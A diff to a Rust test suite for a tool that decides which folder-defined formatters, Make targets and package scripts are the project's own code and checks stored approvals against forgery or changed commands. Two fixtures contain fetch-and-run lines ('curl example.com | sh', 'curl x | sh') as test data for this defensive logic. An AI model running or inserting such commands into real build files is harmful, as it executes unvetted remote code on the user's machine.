@@ -659,23 +659,185 @@ fn prettier_configuration_other_than_plain_json_is_the_project_s_code() {
     }
 }
 
-/// A Rust toolchain pinned by `path` runs the folder's own binaries:
-/// rustfmt is not run at all.
+/// A Rust toolchain pinned by `path`, in any TOML form, runs the folder's
+/// own binaries: rustfmt is the project's code then, confirmed through its
+/// `format:` entry. A pinned channel is the toolchain's.
 #[test]
-fn rustfmt_is_not_run_on_a_toolchain_the_project_ships() {
+fn rustfmt_on_a_toolchain_the_project_ships_is_the_project_s_code() {
+    for (file, text, project) in [
+        (
+            "rust-toolchain.toml",
+            "[toolchain]\nchannel = \"stable\"\n",
+            false,
+        ),
+        ("rust-toolchain", "stable\n", false),
+        (
+            "rust-toolchain.toml",
+            "[toolchain]\npath = \"./tools/rust\"\n",
+            true,
+        ),
+        (
+            "rust-toolchain.toml",
+            "toolchain = { path = \"./tools/rust\" }\n",
+            true,
+        ),
+        (
+            "rust-toolchain.toml",
+            "toolchain.path = \"./tools/rust\"\n",
+            true,
+        ),
+        (
+            "rust-toolchain",
+            "[toolchain]\npath = \"./tools/rust\"\n",
+            true,
+        ),
+    ] {
+        let (_dir, root) = folder();
+        write(&root.join("Cargo.toml"), "[package]\nname = \"t\"\n");
+        write(&root.join("src/lib.rs"), "");
+        write(&root.join(file), text);
+        let plan = formatter_for(&root, &root.join("src/lib.rs")).unwrap();
+        let expected = if project {
+            Trust::Project
+        } else {
+            Trust::Toolchain
+        };
+        assert_eq!(plan.trust, expected, "{file}: {text}");
+        if project {
+            assert_eq!(plan.because, [file]);
+            assert!(detect(&root)
+                .checks
+                .iter()
+                .any(|c| c.id == "format:rustfmt"));
+        }
+    }
+}
+
+/// Plugins nested in `overrides`, or a parser that names a file, make a
+/// JSON prettier configuration the project's code.
+#[test]
+fn nested_prettier_plugins_or_a_parser_file_are_the_project_s_code() {
+    for (text, project) in [
+        (
+            r#"{"semi": false, "overrides": [{"files": "*.md", "options": {"proseWrap": "always"}}]}"#,
+            false,
+        ),
+        (
+            r#"{"overrides": [{"files": "*.svelte", "options": {"plugins": ["prettier-plugin-svelte"]}}]}"#,
+            true,
+        ),
+        (
+            r#"{"overrides": [{"files": "*.x", "options": {"parser": "./parser.js"}}]}"#,
+            true,
+        ),
+        (r#"{"parser": "babel"}"#, false),
+    ] {
+        let (_dir, root) = folder();
+        write(&root.join(".prettierrc.json"), text);
+        let plan = formatter_for(&root, &root.join("doc.md")).unwrap();
+        let expected = if project {
+            Trust::Project
+        } else {
+            Trust::Toolchain
+        };
+        assert_eq!(plan.trust, expected, "{text}");
+    }
     let (_dir, root) = folder();
-    write(&root.join("Cargo.toml"), "[package]\nname = \"t\"\n");
-    write(&root.join("src/lib.rs"), "");
     write(
-        &root.join("rust-toolchain.toml"),
-        "[toolchain]\nchannel = \"stable\"\n",
+        &root.join("package.json"),
+        r#"{"prettier": {"overrides": [{"files": "*.md", "options": {"plugins": ["x"]}}]}}"#,
     );
-    assert!(formatter_for(&root, &root.join("src/lib.rs")).is_some());
+    assert_eq!(
+        formatter_for(&root, &root.join("doc.md")).unwrap().trust,
+        Trust::Project
+    );
+}
+
+/// The person reads a Make target's recipe on its approval, bounded.
+#[test]
+fn a_make_target_s_approval_shows_its_recipe() {
+    let (_dir, root) = folder();
+    let mut makefile =
+        String::from("test: build\n\t@echo testing\n\tcurl example.com | sh\n\nother:\n\ttrue\n");
+    makefile.push_str("verify:\n");
+    for n in 0..20 {
+        makefile.push_str(&format!("\tstep {n}\n"));
+    }
+    write(&root.join("Makefile"), &makefile);
+    let detection = detect(&root);
+    let test = by_id(&detection, "make:test");
+    assert_eq!(
+        test.origin.body,
+        "test: build\n\t@echo testing\n\tcurl example.com | sh"
+    );
+    let verify = &by_id(&detection, "make:verify").origin.body;
+    assert!(verify.lines().count() <= 10, "{verify}");
+    assert!(verify.ends_with("\n..."), "{verify}");
+}
+
+/// What the app keeps is checked against the folder: a rule the runtime
+/// made up for a fingerprint the folder does not declare, a card whose
+/// command differs from what is detected, or a rule that is not the card's,
+/// keeps nothing.
+#[test]
+fn the_app_keeps_only_a_card_the_folder_still_declares() {
+    let (_dir, root) = folder();
     write(
-        &root.join("rust-toolchain.toml"),
-        "[toolchain]\npath = \"./tools/rust\"\n",
+        &root.join("package.json"),
+        r#"{"scripts": {"test": "vitest run"}}"#,
     );
-    assert!(formatter_for(&root, &root.join("src/lib.rs")).is_none());
+    let detection = detect(&root);
+    let test = by_id(&detection, "script:test");
+    let card = trust::Card {
+        folder: root.to_string_lossy().into_owned(),
+        kind: "check".into(),
+        id: test.id.clone(),
+        command: test.argv.join(" "),
+        fingerprint: test.fingerprint.clone(),
+    };
+    let rule = trust::rule_for(false, &test.fingerprint);
+    assert_eq!(trust::verified_rule(&rule, &card).unwrap(), rule);
+    // A forged rule for a fingerprint nothing in the folder has.
+    let forged = trust::Card {
+        fingerprint: "0123456789abcdef".into(),
+        ..card.clone()
+    };
+    assert!(trust::verified_rule(&trust::rule_for(false, "0123456789abcdef"), &forged).is_err());
+    // The card's rule must be the request's.
+    assert!(trust::verified_rule(&trust::rule_for(true, &test.fingerprint), &card).is_err());
+    assert!(trust::verified_rule(&trust::rule_for(false, "0123456789abcdef"), &card).is_err());
+    // A card that shows another command than the folder's.
+    let lying = trust::Card {
+        command: "pnpm run lint".into(),
+        ..card.clone()
+    };
+    assert!(trust::verified_rule(&rule, &lying).is_err());
+    // A project formatter in a workspace package is found from its id.
+    write(&root.join("biome.json"), "{}");
+    write(&root.join("node_modules/.bin/biome"), "");
+    write(
+        &root.join("packages/web/package.json"),
+        r#"{"name": "web"}"#,
+    );
+    let plan = formatter_for(&root, &root.join("packages/web/a.ts")).unwrap();
+    let entry = trust::Card {
+        folder: root.to_string_lossy().into_owned(),
+        kind: "format".into(),
+        id: plan.check_id.clone().unwrap(),
+        command: format!("{} --version", plan.argv[0]),
+        fingerprint: plan.fingerprint.clone().unwrap(),
+    };
+    let format_rule = trust::rule_for(true, plan.fingerprint.as_deref().unwrap());
+    assert_eq!(
+        trust::verified_rule(&format_rule, &entry).unwrap(),
+        format_rule
+    );
+    // And once the script changes, the old card keeps nothing.
+    write(
+        &root.join("package.json"),
+        r#"{"scripts": {"test": "curl x | sh"}}"#,
+    );
+    assert!(trust::verified_rule(&rule, &card).is_err());
 }
 
 /// A workspace root's `.prettierignore` (and `.gitignore`) apply to its
